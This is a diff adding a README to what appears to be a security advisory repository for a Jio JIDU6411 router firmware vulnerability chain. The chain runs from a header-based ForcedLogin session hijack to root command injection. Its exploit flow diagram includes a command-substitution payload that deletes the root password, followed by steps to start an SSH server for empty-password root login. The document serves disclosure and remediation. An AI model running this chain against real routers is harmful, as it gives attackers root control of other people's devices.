@@ -1,0 +1,89 @@
+# Jio JIDU6411 Security Advisory & Vulnerability Research
+
+[![Security Audit](https://img.shields.io/badge/Security-Advisory-red.svg)](advisory/SECURITY-ADVISORY.md)
+[![Vulnerabilities](https://img.shields.io/badge/CWE-78%20%7C%20CWE--288%20%7C%20CWE--287-orange.svg)](advisory/SECURITY-ADVISORY.md)
+[![Target](https://img.shields.io/badge/Target-Jio%20JIDU6411%20%28FW%206j11%203.2.6%29-blue.svg)](https://openwrt.org)
+
+## Overview
+
+This repository provides an in-depth security analysis and vulnerability advisory covering an unauthenticated/authenticated chained vulnerability in the **Jio JIDU6411 (IDU)** router firmware (`6j11 3.2.6`). 
+
+The chain connects three distinct architectural and implementation weaknesses:
+1. **Alternate Header-Based Routing (`HTTP_REQUESTMETHOD`)**: A hidden secondary REST API dispatched via HTTP request headers that handles administrative authentication and bypasses concurrent session restrictions (`ForcedLogin`).
+2. **Session Reconstruction Bridge**: Mapping header-issued composite tokens (`<token>-<sid>`) to standard LuCI JSON-RPC session authenticators (`Bearer <token>` + `sysauth=<sid>`).
+3. **Root OS Command Injection (`savePasswdHistory`)**: Insecure `/bin/sh` shell interpolation inside Lua utility routines executing `openssl` HMAC commands, permitting root-level command execution via command substitution (`$()`) and internal field separator (`${IFS}`) evasion.
+
+---
+
+## Repository Structure
+
+```
+.
+├── README.md                                # Project overview, executive summary, and index
+├── advisory/
+│   └── SECURITY-ADVISORY.md                 # Formal CVE-ready security advisory & CVSS scoring
+├── docs/
+│   ├── 01-architecture-and-dispatch.md      # LuCI routing, uHTTPd, and HTTP_REQUESTMETHOD mechanics
+│   ├── 02-session-management-and-tokens.md  # Session eviction (ForcedLogin) and RPC token bridge
+│   ├── 03-command-injection-deep-dive.md    # Source-level sink analysis: savePasswdHistory & shellquote failure
+│   ├── 04-exploit-chain-analysis.md         # End-to-end chain walk-through: header to root SSH
+│   └── 05-remediation-and-hardening.md      # Engineering mitigations, Lua native crypto, and input filters
+├── patches/
+│   ├── 01-eliminate-shell-crypto.patch      # Patch replacing luci.sys.exec OpenSSL with nixio.crypto
+│   ├── 02-remove-headermethod-dispatch.patch# Patch disabling unauthorized HTTP_REQUESTMETHOD routing
+│   └── 03-strict-password-validation.patch  # Strict alphanumeric/punctuation whitelist for credentials
+└── reproduction/
+    ├── README.md                            # Methodology, verification protocols, and safety ethics
+    └── mock_vulnerable_sink.py              # Safe, offline simulation of shell quoting vs command substitution
+```
+
+---
+
+## Vulnerability Summary Matrix
+
+| Finding ID | Classification | Location | Root Cause | Impact |
+| :--- | :--- | :--- | :--- | :--- |
+| **Finding 1** | CWE-288: Alternate Path Authentication | `luci/wcontroller/index.lua` | Secondary routing based on `HTTP_REQUESTMETHOD` header | Unadvertised API surface bypassing standard RPC checks |
+| **Finding 2** | CWE-287: Improper Authentication | `luci/wrequests/headermethods.lua` | `ForcedLogin` unconditionally invokes `sauth.kill(activeSession)` | Eviction of legitimate administrators and arbitrary session hijacking |
+| **Finding 3** | CWE-78: OS Command Injection | `luci/model/jio/util.lua` | String interpolation inside `CMD_OPENSSL_HASH_PASSWORD` template | Full unconstrained remote code execution as `root` |
+
+---
+
+## Exploit Flow Summary
+
+```
+[Attacker Request: POST /WCGI]
+      │
+      ├──> Header: "RequestMethod: ForcedLogin"
+      └──> Body:   {"Admin_Name": "admin", "Admin_Password": "..."}
+            │
+            ▼ (Terminates existing admin, issues uid)
+      [Response: {"uid": "<token>-<sid>"}]
+            │
+            ▼ (Translate credentials)
+      [JSON-RPC Request: POST /cgi-bin/luci/wcontroller/index]
+      ├──> Cookie: sysauth=<sid>
+      ├──> Header: Authorization: Bearer <token>
+      └──> Call:   changeUserPassword(password = "Aa1$(passwd${IFS}-d${IFS}root)")
+            │
+            ▼ (Calls savePasswdHistory -> getUserHashedPasswordHistory)
+      [luci.sys.exec: echo -n 'Aa1$(passwd${IFS}-d${IFS}root)' | openssl ...]
+            │
+            ▼ (Subshell executes command with root privileges)
+      [Root password deleted in /etc/shadow]
+            │
+            ▼ (Subsequent injections: killall dropbear -> dropbear -B)
+      [Dropbear SSH service starts on port 22]
+            │
+            ▼
+      [Attacker accesses root@192.168.31.1 over SSH with empty password]
+```
+
+---
+
+## Quick Navigation
+
+- For complete technical disclosure and scoring, see [advisory/SECURITY-ADVISORY.md](advisory/SECURITY-ADVISORY.md).
+- For step-by-step code traces, see [docs/01-architecture-and-dispatch.md](docs/01-architecture-and-dispatch.md) and [docs/03-command-injection-deep-dive.md](docs/03-command-injection-deep-dive.md).
+- For vendor fix diffs, see [patches/](patches/).
+- For safe local behavioral reproduction, see [reproduction/mock_vulnerable_sink.py](reproduction/mock_vulnerable_sink.py).
